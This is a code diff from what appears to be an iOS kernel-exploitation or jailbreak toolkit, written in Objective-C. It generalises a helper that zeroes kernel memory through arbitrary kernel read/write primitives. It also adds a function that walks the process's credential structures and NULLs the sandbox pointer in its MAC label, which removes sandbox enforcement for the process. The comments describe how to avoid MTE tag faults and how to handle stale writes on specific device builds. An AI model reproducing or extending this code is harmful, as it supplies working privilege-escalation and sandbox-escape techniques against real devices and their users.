@@ -221,25 +221,22 @@ static BOOL FindExtension(SandboxWalk *walk, uint64_t set, const char *path,
     return Fail(walk, @"own container extension not found in the set");
 }
 
-// Clear the extension's path length with the zero carrier only.
+// Clear one kernel qword with the zero carrier and confirm the store landed.
 //
-// The unsigned-max carrier must not be used on this record: it treats
+// The unsigned-max carrier must not be used on small heap records: it treats
 // target-0x1f0 as an object and reads fields of it, which lands in a
 // neighbouring heap allocation with a different MTE tag and faults. The zero
-// carrier touches exactly the eight target bytes. The original length is
-// therefore never written back; releasing the extension handle afterwards
-// makes the kernel unlink and free the whole record instead.
-static BOOL ClearLength(SandboxWalk *walk, uint64_t extension) {
-    const uint64_t address = extension + kExtensionLengthOffset;
+// carrier touches exactly the eight target bytes. The zero program can finish
+// its store after the load returns (seen as a stale readback on
+// iPhone12,1/24B156), so a non-zero readback is retried after a pause, and the
+// clear is issued once more.
+static BOOL ZeroWord(SandboxWalk *walk, uint64_t address, const char *what) {
     if (krw_kzero64(address) != KRWStatusOK) {
-        return Fail(walk, @"length clear failed: %@", krw_last_error());
+        return Fail(walk, @"%s clear failed: %@", what, krw_last_error());
     }
-    // The zero program can finish its store after the load returns (seen as
-    // a stale readback on iPhone12,1/24B156), so a non-zero readback is
-    // retried after a pause, and the clear is issued once more.
     uint64_t check = ~0ULL;
     for (int attempt = 0; attempt < 4; ++attempt) {
-        if (!Read(walk, address, &check, sizeof check, "length readback")) {
+        if (!Read(walk, address, &check, sizeof check, "zero readback")) {
             return NO;
         }
         if (check == 0) return YES;
@@ -257,10 +254,16 @@ static BOOL ClearLength(SandboxWalk *walk, uint64_t extension) {
         int status = tagging ? krw_kzero64(address) :
             krw_kwritebuf(address, &zero, sizeof zero);
         if (status != KRWStatusOK) {
-            return Fail(walk, @"length clear failed: %@", krw_last_error());
+            return Fail(walk, @"%s clear failed: %@", what, krw_last_error());
         }
     }
-    return Fail(walk, @"length readback 0x%llx after clear", check);
+    return Fail(walk, @"%s readback 0x%llx after clear", what, check);
+}
+
+// The extension record is discarded by releasing its handle afterwards, so
+// the original length is never written back.
+static BOOL ClearLength(SandboxWalk *walk, uint64_t extension) {
+    return ZeroWord(walk, extension + kExtensionLengthOffset, "length");
 }
 
 NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
@@ -378,6 +381,78 @@ NSDictionary<NSString *, NSString *> *krw_sandbox_issue_tokens(
         ElapsedMilliseconds(start));
     if (failure) *failure = walk->failure;
     return tokens.count ? tokens : nil;
+}
+
+// Runtime equivalent of the no-sandbox entitlement: clear the process's MAC
+// sandbox pointer in its cred label. Unsandboxed daemons run with a NULL slot,
+// so every sandbox hook then allows the operation; Unix permissions, APFS
+// flags and code signing still apply. This lasts for the life of the process
+// and must be the last sandbox-related kernel write: never issue, consume or
+// release a sandbox extension after it.
+BOOL krw_sandbox_drop(krw_log_block_t logger, NSString **failure) {
+    SandboxWalk state = {.logger = logger};
+    SandboxWalk *walk = &state;
+    const uint64_t start = mach_absolute_time();
+    KRWProcessLayout layout = {0};
+    KRWInfo info = krw_info();
+    if (!krw_is_ready() || !krw_process_layout(&layout)) {
+        Fail(walk, @"kernel read/write or the process layout is unavailable");
+        if (failure) *failure = walk->failure;
+        return NO;
+    }
+
+    BOOL openedSession = info.bulkReadWindowSize != 0 &&
+        krw_kread_bulk_session_begin() == KRWStatusOK;
+
+    uint64_t proc = 0, ro = 0, backref = 0, cred = 0, label = 0;
+    BOOL ok =
+        FindSelfProc(walk, &layout, info.kernelSlide, &proc) &&
+        ReadPointer(walk, proc + layout.procROOffset, &ro, "p_proc_ro") &&
+        ReadPointer(walk, ro, &backref, "proc_ro backref");
+    if (ok && (backref | 0x0f00000000000000ULL) !=
+            (proc | 0x0f00000000000000ULL)) {
+        ok = Fail(walk, @"proc_ro backref 0x%llx != proc 0x%llx", backref,
+                  proc);
+    }
+    if (ok) {
+        ok = ReadPointer(walk, ro + layout.procROCredOffset, &cred,
+                         "p_ucred") &&
+            ReadPointer(walk, cred + layout.credLabelOffset, &label,
+                        "cr_label");
+        if (ok && !IsKernelPointer(label)) {
+            ok = Fail(walk, @"cr_label 0x%llx is not a kernel address", label);
+        }
+    }
+    if (ok) {
+        const uint64_t slot = label + layout.labelSandboxOffset;
+        uint64_t raw = 0;
+        if (!Read(walk, slot, &raw, sizeof raw, "sandbox slot")) {
+            ok = NO;
+        } else {
+            const uint64_t sandbox = Strip(raw);
+            if (raw == 0 || sandbox == 0) {
+                Log(walk, @"sandbox already dropped at slot 0x%llx", slot);
+            } else if (!IsKernelPointer(sandbox)) {
+                ok = Fail(walk, @"sandbox slot 0x%llx holds invalid pointer "
+                           @"0x%llx", slot, raw);
+            } else {
+                Log(walk, @"dropping sandbox 0x%llx at slot 0x%llx "
+                    @"(label 0x%llx)", sandbox, slot, label);
+                if (!ZeroWord(walk, slot, "sandbox slot")) {
+                    ok = NO;
+                } else {
+                    Log(walk, @"sandbox dropped: slot 0x%llx is NULL; no "
+                        @"extension calls after this point", slot);
+                }
+            }
+        }
+    }
+
+    if (openedSession) krw_kread_bulk_session_end();
+    Log(walk, @"sandbox drop %@, %u kernel reads, %llu ms",
+        ok ? @"ok" : @"failed", walk->reads, ElapsedMilliseconds(start));
+    if (failure) *failure = walk->failure;
+    return ok;
 }
 
 #pragma mark - File ownership
